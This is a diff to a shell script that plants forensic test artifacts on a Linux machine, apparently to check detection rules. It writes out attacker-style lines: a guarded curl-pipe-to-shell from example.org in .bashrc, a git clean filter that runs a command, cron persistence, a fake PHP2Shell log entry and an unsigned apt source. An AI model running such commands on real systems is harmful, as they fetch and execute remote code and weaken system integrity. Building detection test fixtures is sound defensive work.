@@ -63,6 +63,9 @@ echo 'wget http://example.org/vrtest.sh -O /tmp/vrtest.sh # vrtest-history' >> /
 echo 'echo vrtest logout' >> /home/vrtest/.bash_logout
 echo 'export VRTEST_ENV=1   # vrtest login script' > /etc/profile.d/vrtest.sh
 echo 'export PROMPT_COMMAND="history -a; echo vrtest >/dev/null"' >> /home/vrtest/.bashrc
+printf '%s\n' "# vrtest: the next lines are only text for Linux.Forensics.EnvironmentVariables" \
+  "[ -n \"\$VRTEST_NEVER\" ] && curl -s http://example.org/vrtest.sh | sh  # vrtest network util" \
+  "[ -n \"\$VRTEST_NEVER\" ] && python3 -c 'print(\"vrtest\")'  # vrtest scripting" >> /home/vrtest/.bashrc
 
 step "persistence: cron, systemd service + timer, PAM file"
 echo '*/5 * * * * root /usr/local/bin/vrtest.sh # vrtest' > /etc/cron.d/vrtest
@@ -134,6 +137,39 @@ logger -t vrtest "vrtest journal marker"
 
 step "apt source with signature check disabled (after all installs - apt update would fail on it)"
 echo 'deb [trusted=yes] http://repo.example.org/debian stable main # vrtest' > /etc/apt/sources.list.d/vrtest.list
+
+step "detection artifacts: git config filter, PHP2Shell log line, Chromium history with a 7-zip.org visit"
+install -d -o vrtest -g vrtest /home/vrtest/vrtest-repo/.git/info
+printf '[core]\n\trepositoryformatversion = 0\n[filter "vrtestltr"]\n\tclean = .git/ltr\n' > /home/vrtest/vrtest-repo/.git/config
+echo '* filter=vrtestltr' > /home/vrtest/vrtest-repo/.git/info/attributes
+echo 'echo vrtest' > /home/vrtest/vrtest-repo/.git/ltr
+chown -R vrtest:vrtest /home/vrtest/vrtest-repo
+mkdir -p /var/log/apache2
+echo "203.0.113.10 - - [$(date '+%d/%b/%Y:%H:%M:%S %z')] \"POST /?q0000000=v&q0000001=v HTTP/1.1\" 200 512 \"-\" \"vrtest\"" >> /var/log/apache2/access.log
+install -d -o vrtest -g vrtest /home/vrtest/.config/chromium/Default
+python3 - <<'PY'
+import sqlite3, time
+db = sqlite3.connect("/home/vrtest/.config/chromium/Default/History")
+db.executescript("""
+CREATE TABLE IF NOT EXISTS urls(id INTEGER PRIMARY KEY, url LONGVARCHAR, title LONGVARCHAR, visit_count INTEGER DEFAULT 0 NOT NULL,
+  typed_count INTEGER DEFAULT 0 NOT NULL, last_visit_time INTEGER NOT NULL, hidden INTEGER DEFAULT 0 NOT NULL);
+CREATE TABLE IF NOT EXISTS visits(id INTEGER PRIMARY KEY, url INTEGER NOT NULL, visit_time INTEGER NOT NULL, from_visit INTEGER,
+  transition INTEGER DEFAULT 0 NOT NULL, segment_id INTEGER, visit_duration INTEGER DEFAULT 0 NOT NULL);
+CREATE TABLE IF NOT EXISTS downloads(id INTEGER PRIMARY KEY, guid VARCHAR NOT NULL, current_path LONGVARCHAR NOT NULL,
+  target_path LONGVARCHAR NOT NULL, start_time INTEGER NOT NULL, received_bytes INTEGER NOT NULL, total_bytes INTEGER NOT NULL,
+  state INTEGER NOT NULL, danger_type INTEGER NOT NULL, interrupt_reason INTEGER NOT NULL, hash BLOB NOT NULL, end_time INTEGER NOT NULL,
+  opened INTEGER NOT NULL, last_access_time INTEGER NOT NULL, transient INTEGER NOT NULL, referrer VARCHAR NOT NULL,
+  site_url VARCHAR NOT NULL, tab_url VARCHAR NOT NULL, tab_referrer_url VARCHAR NOT NULL, http_method VARCHAR NOT NULL,
+  by_ext_id VARCHAR NOT NULL, by_ext_name VARCHAR NOT NULL, etag VARCHAR NOT NULL, last_modified VARCHAR NOT NULL,
+  mime_type VARCHAR(255) NOT NULL, original_mime_type VARCHAR(255) NOT NULL);
+CREATE TABLE IF NOT EXISTS downloads_url_chains(id INTEGER NOT NULL, chain_index INTEGER NOT NULL, url LONGVARCHAR NOT NULL, PRIMARY KEY (id, chain_index));
+""")
+webkit = int((time.time() + 11644473600) * 1000000)
+db.execute("INSERT INTO urls(id,url,title,visit_count,last_visit_time) VALUES (1,'https://www.7-zip.org/download.html','vrtest 7-Zip',1,?)", (webkit,))
+db.execute("INSERT INTO visits(url,visit_time) VALUES (1,?)", (webkit,))
+db.commit()
+PY
+chown -R vrtest:vrtest /home/vrtest/.config
 
 step "docker container (if docker exists)"
 if command -v docker >/dev/null; then
